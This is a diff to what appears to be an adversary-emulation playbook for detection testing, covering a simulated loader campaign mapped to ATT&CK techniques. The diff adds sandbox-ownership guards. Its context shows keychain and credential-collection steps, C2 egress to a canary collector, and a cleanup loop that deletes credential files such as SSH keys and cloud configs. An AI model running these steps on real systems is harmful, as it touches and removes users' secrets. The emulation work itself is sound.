@@ -47,6 +47,7 @@ window, and mean time from the lure's first fetch to the first alert is within t
 `id: step-01` · identity `developer` · [`T1204.002`](https://attack.mitre.org/techniques/T1204/002/) · platforms `linux` `macos`
 
 ```bash
+rm -rf /tmp/cortexsim-mp-027 && mkdir -m 700 /tmp/cortexsim-mp-027 || { echo "sandbox /tmp/cortexsim-mp-027 could not be created fresh: something else is at that path" >&2; exit 1; }
 mkdir -p /tmp/cortexsim-mp-027/stocks-pattern-analyzer/.cache
 dig +short en.stockslab.org @${LAB_RESOLVER:-127.0.0.53}
 cd /tmp/cortexsim-mp-027/stocks-pattern-analyzer
@@ -109,6 +110,7 @@ PY
 `id: step-02` · identity `developer` · [`T1059.006`](https://attack.mitre.org/techniques/T1059/006/) · platforms `linux` `macos` · descends from `step-01` via `process_lineage`
 
 ```bash
+s=$(stat -c %F:%u:%a /tmp/cortexsim-mp-027 2>/dev/null || stat -f %HT:%u:%Lp /tmp/cortexsim-mp-027 2>/dev/null); [ "$s" = "directory:$(id -u):700" ] || [ "$s" = "Directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-027 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 cd /tmp/cortexsim-mp-027/stocks-pattern-analyzer
 python3 - <<'PY'
 import hashlib
@@ -144,6 +146,7 @@ PY
 `id: step-03` · identity `developer` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `linux` `macos` · descends from `step-02` via `process_lineage`
 
 ```bash
+s=$(stat -c %F:%u:%a /tmp/cortexsim-mp-027 2>/dev/null || stat -f %HT:%u:%Lp /tmp/cortexsim-mp-027 2>/dev/null); [ "$s" = "directory:$(id -u):700" ] || [ "$s" = "Directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-027 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 dig +short getstockprice.com @${LAB_RESOLVER:-127.0.0.53}
 dig +short cdn.clubinfo.io @${LAB_RESOLVER:-127.0.0.53}
 python3 - <<'PY'
@@ -183,6 +186,7 @@ PY
 `id: step-04` · identity `developer` · [`T1036.005`](https://attack.mitre.org/techniques/T1036/005/) · platforms `linux` `macos` · descends from `step-03` via `process_lineage`
 
 ```bash
+s=$(stat -c %F:%u:%a /tmp/cortexsim-mp-027 2>/dev/null || stat -f %HT:%u:%Lp /tmp/cortexsim-mp-027 2>/dev/null); [ "$s" = "directory:$(id -u):700" ] || [ "$s" = "Directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-027 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 mkdir -p /tmp/cortexsim-mp-027/.rn
 python3 - <<'PY'
 import base64, os, shutil, subprocess
@@ -210,6 +214,7 @@ PY
 `id: step-05` · identity `developer` · [`T1555.001`](https://attack.mitre.org/techniques/T1555/001/) · platforms `linux` `macos` · descends from `step-03` via `process_lineage`
 
 ```bash
+s=$(stat -c %F:%u:%a /tmp/cortexsim-mp-027 2>/dev/null || stat -f %HT:%u:%Lp /tmp/cortexsim-mp-027 2>/dev/null); [ "$s" = "directory:$(id -u):700" ] || [ "$s" = "Directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-027 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 python3 - <<'PY'
 import base64, glob, gzip, json, os, platform, random, socket, getpass, sys
 import urllib.request, urllib.error
@@ -284,6 +289,7 @@ PY
 **macos**
 
 ```bash
+s=$(stat -c %F:%u:%a /tmp/cortexsim-mp-027 2>/dev/null || stat -f %HT:%u:%Lp /tmp/cortexsim-mp-027 2>/dev/null); [ "$s" = "directory:$(id -u):700" ] || [ "$s" = "Directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-027 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 security list-keychains -d user
 python3 - <<'PY'
 import base64, glob, gzip, json, os, platform, random, socket, getpass, sys
@@ -366,6 +372,7 @@ PY
 `id: step-06` · identity `container-runtime` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `linux` `macos` · descends from `step-03` via `shared_entity`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I 2>/dev/null | awk '{print $1}')
@@ -373,7 +380,7 @@ SRC_IP=$(hostname -I 2>/dev/null | awk '{print $1}')
 [ -n "$SRC_IP" ] || SRC_IP=127.0.0.1
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un developer 2>/dev/null || id -un)
-cat > /tmp/mp-027-ngfw-eal.yml <<YML
+cat > "$C/mp-027-ngfw-eal.yml" <<YML
 campaign_id: CMP-MP-027
 name: "Slow Pisces RN Loader C2 egress from the developer workstation"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -408,7 +415,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-027-ngfw-eal.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-027-ngfw-eal.yml" --live
 echo cortexsim-mp-027-step06-ngfw-eal-rn-loader-egress-emitted
 ```
 
@@ -434,7 +441,7 @@ echo cortexsim-mp-027-step06-ngfw-eal-rn-loader-egress-emitted
 ```bash
 for h in /home/* /Users/* /root; do for f in Public/__init__.py Library/Keychains/login.keychain-db .local/share/keyrings/login.keyring .aws/credentials .kube/config .ssh/id_ed25519; do grep -qs cortexsim-mp-027 "$h/$f" && rm -f "$h/$f"; done; done; true
 find /home /Users /root -maxdepth 6 -name .cortexsim-mp-027-created 2>/dev/null | sort -r | while read -r m; do rm -f "$m"; rmdir "$(dirname "$m")" 2>/dev/null; done; true
-rm -rf /tmp/cortexsim-mp-027 /tmp/mp-027-ngfw-eal.yml
+rm -rf /tmp/cortexsim-mp-027
 echo cortexsim-mp-027-cleanup-complete
 ```
 
